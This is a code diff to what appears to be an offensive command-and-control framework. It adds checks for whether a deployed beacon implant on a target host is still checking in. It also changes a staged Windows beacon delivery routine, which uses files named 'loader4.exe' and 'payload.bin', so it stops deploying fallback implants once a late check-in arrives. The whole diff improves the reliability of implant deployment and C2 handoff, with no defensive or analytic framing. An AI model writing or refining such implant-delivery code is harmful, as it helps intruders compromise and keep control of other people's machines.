@@ -238,22 +238,60 @@ def _beacon_is_live(target: str, sessions_dir: Path, client_id: str = "") -> boo
         beacon's poll cadence (6s sleep): anything older means the
         implant is gone or unreachable and a fresh deploy is correct.
     """
-    try:
-        from core.config import load_payload
+    return bool(_live_beacon_client(target, sessions_dir, client_id))
 
-        payload = load_payload() or {}
-    except Exception:
-        payload = {}
-    client_id, stamp = _beacon_checkin(target, sessions_dir, payload, client_id)
-    if not client_id or not stamp:
+
+def _checkin_is_live(stamp: str) -> bool:
+    """Return True when one C2 result timestamp is inside the liveness window.
+
+    Args:
+        stamp: ISO-8601 result timestamp from a beacon record.
+
+    Returns:
+        True when the record is fresh enough to mean the implant still
+        reports; False on a missing/unparseable timestamp.
+    """
+    if not stamp:
         return False
     try:
         moment = datetime.fromisoformat(stamp.replace("Z", "+00:00"))
         if moment.tzinfo is None:
             moment = moment.replace(tzinfo=UTC)
         return (datetime.now(UTC) - moment).total_seconds() <= BEACON_LIVENESS_S
-    except Exception:
+    except (ValueError, TypeError):
         return False
+
+
+def _live_beacon_client(target: str, sessions_dir: Path, client_id: str = "") -> str:
+    """Return a freshly reporting beacon client id for ``target``, if any.
+
+    The expected ``client_id`` is preferred, but a late check-in from a
+    previous stage (or a re-armed handoff whose beacon came back under
+    another id) still counts: once any beacon for the host reports inside
+    the liveness window the delivery ladder must stop trying to deploy a
+    second implant and hand the live client to the beacon loop.
+
+    Args:
+        target: Host to look up.
+        sessions_dir: Sessions directory holding beacon history.
+        client_id: Expected beacon id; empty accepts any client.
+
+    Returns:
+        The live client id, or an empty string when none reports.
+    """
+    try:
+        from core.config import load_payload
+
+        payload = load_payload() or {}
+    except Exception:
+        payload = {}
+    wanted = str(client_id or "").strip()
+    candidates = [wanted, ""] if wanted else [""]
+    for expected in candidates:
+        found, stamp = _beacon_checkin(target, sessions_dir, payload, expected)
+        if found and _checkin_is_live(stamp):
+            return found
+    return ""
 
 
 def _wait_for_beacon_client(
@@ -1357,7 +1395,7 @@ _CHAIN_PREP_STEPS: str = (
 _CHAIN_PREP_DEADLINE_S: float = 1800.0
 _CHAIN_PREP_POLL_S: float = 15.0
 _CHAIN_PREP_MTIME_SKEW_S: float = 5.0
-_COMPRESSLOADER_CHECKIN_WAIT_S: float = 180.0
+_COMPRESSLOADER_CHECKIN_WAIT_S: float = 300.0
 _LOADER_NAME: str = "loader4.exe"
 _STAGE_NAME: str = "payload.bin"
 
@@ -1897,6 +1935,10 @@ def _deliver_windows_beacon(
     client_id = _handoff_client_id(target)
     for index, (name, deploy) in enumerate(stages):
         if index:
+            late = _live_beacon_client(target, sessions_dir, client_id)
+            if late:
+                tlog(f"[handoff] {late} checked in before the {name} fallback; skipping further delivery")
+                return late
             tlog(f"[handoff] no beacon after previous stage; trying {name} fallback")
         try:
             launched = bool(deploy(payload, tlog, sessions_dir, target, client_id))
@@ -1915,6 +1957,10 @@ def _deliver_windows_beacon(
         live_id = _wait_for_beacon_client(target, sessions_dir, payload, stage_wait, tlog, client_id)
         if live_id:
             return live_id
+        late = _live_beacon_client(target, sessions_dir, client_id)
+        if late:
+            tlog(f"[handoff] {name} check-in landed just after the wait; using {late} instead of a fallback")
+            return late
         tlog(f"[handoff] {name} launched but no beacon check-in within {stage_wait:.0f}s")
     return ""
 
